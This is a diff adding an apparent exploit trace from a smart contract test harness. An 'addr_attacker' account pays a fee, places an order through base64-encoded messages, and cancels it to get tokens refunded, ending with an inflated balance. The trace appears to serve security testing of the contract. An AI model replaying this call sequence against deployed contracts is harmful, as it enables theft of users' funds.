@@ -1,0 +1,7 @@
+INSTANTIATE: OK msgs=0
+EXEC[0] sender=addr_attacker msg={"pay_fee":{}} OK msgs=[]
+EXEC[1] sender=addr_attacker msg={"receive":{"amount":"500000000000","msg":"eyJjcmVhdGVfb3JkZXIiOiB7ImFza19kZW5vbSI6ICJ1c2RjIiwgInByaWNlIjogIjEwMDAiLCAib2ZmZXJfZGVub20iOiAiYWRkcl90b2tlbiJ9fQ==","sender":"addr_attacker"}} OK msgs=["{\"wasm\":{\"execute\":{\"contract_addr\":\"cosmos2contract\",\"msg\":\"eyJzZW5kX2ZlZV90b19leGVjdXRvciI6e319\",\"funds\":[{\"denom\":\"inj\",\"amount\":\"10000000000000000\"}]}}}"]
+QUERY[2] {"get_user_orders_ids":{"addr":"addr_attacker"}}: OK ["1"]
+EXEC[3] sender=addr_attacker msg={"cancel_order":{"id":"1"}} OK msgs=["{\"wasm\":{\"execute\":{\"contract_addr\":\"addr_token\",\"msg\":\"eyJ0cmFuc2ZlciI6eyJyZWNpcGllbnQiOiJhZGRyX2F0dGFja2VyIiwiYW1vdW50IjoiNTAwMDAwMDAwMDAwIn19\",\"funds\":[]}}}"]
+BAL addr_attacker [("inj", 99990000000000000000)]
+SUMMARY accepted=3 denied=0 violations=0
